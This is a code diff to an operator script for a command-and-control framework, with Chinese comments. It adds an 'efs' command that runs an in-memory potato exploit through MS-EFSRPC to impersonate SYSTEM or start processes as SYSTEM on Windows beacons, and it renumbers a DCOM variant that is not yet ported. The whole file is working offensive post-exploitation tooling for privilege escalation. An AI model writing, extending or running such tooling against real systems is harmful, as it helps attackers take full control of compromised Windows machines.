@@ -63,15 +63,29 @@ _c_run.setPreHook(function (id, cmdline, parsed_json) {
     runTail(id, cmdline, 1, parsed_json["cmd"], "Task: potato spawn (BOF, spooler)");
 });
 
-// mode 2：变体触发端（DCOM/RpcSs/EFS…），移植进 potato_tail.c 后再用
-var _c_dcom = ax.create_command("dcom", "DCOM-based potato (needs mode 2 ported in potato_tail.c)",
+// mode 2：EFS-RPC 触发（EfsPotato / SharpEfsPotato 路线，MS-EFSRPC EfsRpcOpenFileRaw）
+// 不带 cmd → 触发后把 SYSTEM 令牌塞进当前会话；带 cmd → 以 SYSTEM 起进程
+var _c_efs = ax.create_command("efs", "Impersonate SYSTEM via MS-EFSRPC (EfsPotato route)",
+                               "potato efs");
+_c_efs.addArgString("cmd", false);
+_c_efs.setPreHook(function (id, cmdline, parsed_json) {
+    var hook = function (task) {
+        if (/BeaconUseToken -> SYSTEM/.test(task.text))
+            ax.agent_set_impersonate(task.agent, "SYSTEM", true);
+        return task;
+    };
+    runTail(id, cmdline, 2, parsed_json["cmd"] || "", "Task: potato efs (BOF, MS-EFSRPC)", hook);
+});
+
+// mode 4：DCOM / RpcSs / WinRM 变体触发（尚未移植，调用会返回明确错误）
+var _c_dcom = ax.create_command("dcom", "DCOM/RpcSs variant trigger (not ported yet)",
                                "potato dcom");
 _c_dcom.setPreHook(function (id, cmdline, parsed_json) {
-    runTail(id, cmdline, 2, "", "Task: potato DCOM (BOF)");
+    runTail(id, cmdline, 4, "", "Task: potato dcom (BOF)");
 });
 
 var cmd_potato = ax.create_command("potato", "SeImpersonate potato family (memory-only BOF)");
-cmd_potato.addSubCommands([_c_selftest, _c_token, _c_run, _c_dcom]);
+cmd_potato.addSubCommands([_c_selftest, _c_token, _c_run, _c_efs, _c_dcom]);
 
 var group_potato = ax.create_commands_group("potato-kit", [cmd_potato]);
 ax.register_commands_group(group_potato, ["beacon"], ["windows"], []);
